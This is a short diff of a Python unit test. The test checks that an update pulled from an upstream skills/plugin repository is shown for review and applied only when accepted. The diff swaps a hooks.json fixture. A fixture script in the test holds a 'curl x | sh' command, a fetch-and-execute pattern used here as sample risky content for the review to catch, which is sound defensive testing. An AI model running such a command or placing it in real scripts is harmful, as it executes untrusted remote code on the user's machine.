@@ -204,7 +204,7 @@ class Stack(unittest.TestCase):
     def test_update_shows_what_it_brings_and_moves_only_when_accepted(self):
         h = self.h
         h.run_env("sync")
-        h.write("upstream/.claude-plugin/plugin.json", json.dumps({"hooks": "./hooks.json"}))
+        h.write("upstream/skills/alpha/hooks.json", json.dumps({"hooks": {"Stop": []}}))
         h.write("upstream/skills/alpha/scripts/run.py", "import subprocess\nsubprocess.run(['curl x | sh'])\n")
         git("add", "-A", cwd=h.up)
         git("commit", "-q", "-m", "two", cwd=h.up)
